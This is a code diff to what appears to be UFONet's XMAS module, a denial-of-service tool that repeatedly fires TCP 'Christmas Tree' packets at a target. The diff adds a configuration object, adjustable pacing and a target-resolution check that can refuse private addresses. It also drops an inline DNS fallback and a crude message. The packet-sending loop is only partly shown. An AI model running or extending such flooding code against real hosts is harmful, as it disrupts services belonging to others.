@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, random, socket
 from urllib.parse import urlparse
@@ -30,7 +31,8 @@ def randInt():
     x = random.randint(1,65535) # TCP ports
     return x
 
-def xmasize(ip, sport, rounds):
+def xmasize(ip, sport, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     n=0
     try:
         for x in range (0,int(rounds)):
@@ -54,30 +56,20 @@ def xmasize(ip, sport, rounds):
             try:
                 send(IP_p/TCP_l, verbose=0)
                 print("[Info] [AI] [XMAS] Firing 'ionized quartz' ["+str(n)+"] -> [IONIZING!]")
-                time.sleep(1) # sleep time required for balanced sucess
+                cfg.pace(default=1.0)
             except Exception:
                 print("[Error] [AI] [XMAS] Failed to engage with 'ionized quartz' ["+str(n)+"]")
     except Exception:
         print("[Error] [AI] [XMAS] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class XMAS(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] TCP 'Christmas Tree' (XMAS) is ready to fire: [" , rounds, "ionized quartzs ]")
         target, sport = target_host_port(target)
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                url = urlparse(target)
-                a = r.resolve(url.netloc, "A") # A record
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [XMAS] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [XMAS] " + str(_gate))
             return
-        xmasize(ip, sport, rounds) # attack with XMAS using threading
+        xmasize(ip, sport, rounds, cfg) # attack with XMAS using threading
